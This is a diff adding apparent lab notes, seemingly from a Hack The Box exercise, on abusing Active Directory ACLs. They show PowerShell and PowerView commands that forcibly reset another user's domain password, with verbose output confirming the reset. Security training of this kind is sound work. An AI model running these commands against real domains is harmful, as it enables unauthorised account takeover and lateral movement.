@@ -1,0 +1,20 @@
+Abusing ACLs
+
+Creating a PSCredential Object -
+
+PS C:\htb> $SecPassword = ConvertTo-SecureString '<PASSWORD HERE>' -AsPlainText -Force
+
+PS C:\htb> $Cred = New-Object System.Management.Automation.PSCredential('INLANEFREIGHT\wley', $SecPassword)
+
+Changing the User's Password:
+-----------------------------
+PS C:\htb> cd C:\Tools\
+PS C:\htb> Import-Module .\PowerView.ps1
+PS C:\htb> Set-DomainUserPassword -Identity damundsen -AccountPassword $damundsenPassword -Credential $Cred -Verbose
+
+VERBOSE: [Get-PrincipalContext] Using alternate credentials
+VERBOSE: [Set-DomainUserPassword] Attempting to set the password for user 'damundsen'
+VERBOSE: [Set-DomainUserPassword] Password for user 'damundsen' successfully reset
+
+
+
